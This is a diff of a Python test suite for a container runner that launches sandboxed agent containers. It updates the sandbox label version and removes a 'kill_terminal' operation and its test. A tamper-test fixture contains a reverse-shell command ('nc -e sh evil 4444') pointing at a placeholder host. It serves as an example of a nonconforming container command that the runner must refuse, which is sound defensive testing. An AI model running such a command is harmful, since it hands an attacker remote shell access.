@@ -50,7 +50,7 @@ def refused(runner, op, body) -> RequestError:
     ("user", "root"),
     ("entrypoint", ["sh"]),
     ("cmd", ["sh", "-c", "id"]),
-    ("labels", {"aida.sandbox": "2"}),
+    ("labels", {"aida.sandbox": "3"}),
     ("host_config", {"Privileged": True}),
 ])
 def test_ensure_refuses_any_other_field(runner, docker, ensure_request, field, value):
@@ -103,7 +103,7 @@ def test_recreate_must_be_a_boolean(runner, ensure_request):
 
 
 def test_other_operations_only_take_an_assessment_id(runner):
-    for op in ("stop", "remove", "status", "kill_terminal"):
+    for op in ("stop", "remove", "status"):
         assert refused(runner, op, {"assessment_id": 1, "force": True}).code == "unknown_field"
         assert refused(runner, op, {}).code == "invalid_request"
         assert refused(runner, op, [1]).code == "invalid_request"
@@ -130,7 +130,7 @@ def test_spec_is_the_phase_0_template(cfg):
     ]
     assert spec["Labels"] == {
         "aida.role": "agent", "aida.assessment.id": "7", "aida.assessment.name": "Acme Corp",
-        "aida.sandbox": "2", "aida.runner": "1",
+        "aida.sandbox": "3", "aida.runner": "1",
     }
     assert spec["HostConfig"] == {
         "NetworkMode": "aida-agent-net-7",
@@ -166,7 +166,7 @@ def test_ensure_creates_the_container_network_and_volumes(runner, docker, ensure
     result = ensure(runner, body)
     assert result["state"] == "running" and result["created"] is True
     assert result["problems"] == []
-    assert result["sandbox"] == "2" and result["managed"] is True
+    assert result["sandbox"] == "3" and result["managed"] is True
     assert result["agent_key_prefix"] == body["agent_key"][:12]
     assert body["agent_key"] not in json.dumps(result)
     assert (result["memory_bytes"], result["cap_add"]) == (4 * 1024**3, ["NET_RAW"])
@@ -256,7 +256,7 @@ def test_image_comes_from_the_configuration_and_may_be_downloaded(ensure_request
     assert refused(runner, "ensure", ensure_request()).code == "image_unavailable"
     assert docker.pulls == []
 
-    docker.pull_makes = {"sandbox": "2"}
+    docker.pull_makes = {"sandbox": "3"}
     runner = Runner(make_config(AIDA_RUNNER_PULL="missing"), docker)
     assert ensure(runner, ensure_request())["created"] is True
     assert docker.pulls == [AGENT_IMAGE]
@@ -332,7 +332,7 @@ def _tamper(docker, name="aida-agent-7", **changes):
                              "Target": "/home/aida/.claude"}], "mounts"),
     ("Config__User", "root", "another user"),
     ("Config__Cmd", ["sh", "-c", "nc -e sh evil 4444"], "command"),
-    ("Config__Labels", {"aida.role": "agent", "aida.assessment.id": "7", "aida.sandbox": "2"},
+    ("Config__Labels", {"aida.role": "agent", "aida.assessment.id": "7", "aida.sandbox": "3"},
      "aida-runner"),
 ])
 def test_nonconforming_container_is_never_started(runner, docker, ensure_request,
@@ -361,7 +361,7 @@ def test_container_made_by_aida_run_is_reported_not_started(runner, docker, ensu
         "Image": docker.images[AGENT_IMAGE]["Id"],
         "Config": {"Image": AGENT_IMAGE, "Env": docker.images[AGENT_IMAGE]["Config"]["Env"],
                    "Labels": {"aida.role": "agent", "aida.assessment.id": "7",
-                              "aida.assessment.name": "Acme", "aida.sandbox": "2"},
+                              "aida.assessment.name": "Acme", "aida.sandbox": "3"},
                    "Cmd": ["sleep", "infinity"], "Entrypoint": None, "User": "",
                    "WorkingDir": "/workspace/Acme_Corp"},
         "HostConfig": {"NetworkMode": "aida-agent-net-7", "Init": True, "CapDrop": ["ALL"],
@@ -439,16 +439,6 @@ def test_list_only_shows_this_install(runner, docker, ensure_request):
     listed = runner.dispatch("list", {})["containers"]
     assert [c["assessment_id"] for c in listed] == [3, 12]
     assert all("agent_key" not in json.dumps(c).replace("agent_key_prefix", "") for c in listed)
-
-
-def test_kill_terminal_runs_the_fixed_command(runner, docker, ensure_request):
-    assert runner.dispatch("kill_terminal", {"assessment_id": 7}) == {"assessment_id": 7,
-                                                                      "killed": False}
-    ensure(runner, ensure_request())
-    assert runner.dispatch("kill_terminal", {"assessment_id": 7})["killed"] is True
-    assert docker.execs[-1] == ("aida-agent-7", ["tmux", "kill-session", "-t", "aida"], "aida")
-    docker.exec_codes["tmux"] = 1  # no session
-    assert runner.dispatch("kill_terminal", {"assessment_id": 7})["killed"] is False
 
 
 def test_reconcile_reattaches_the_backend(runner, docker, ensure_request):
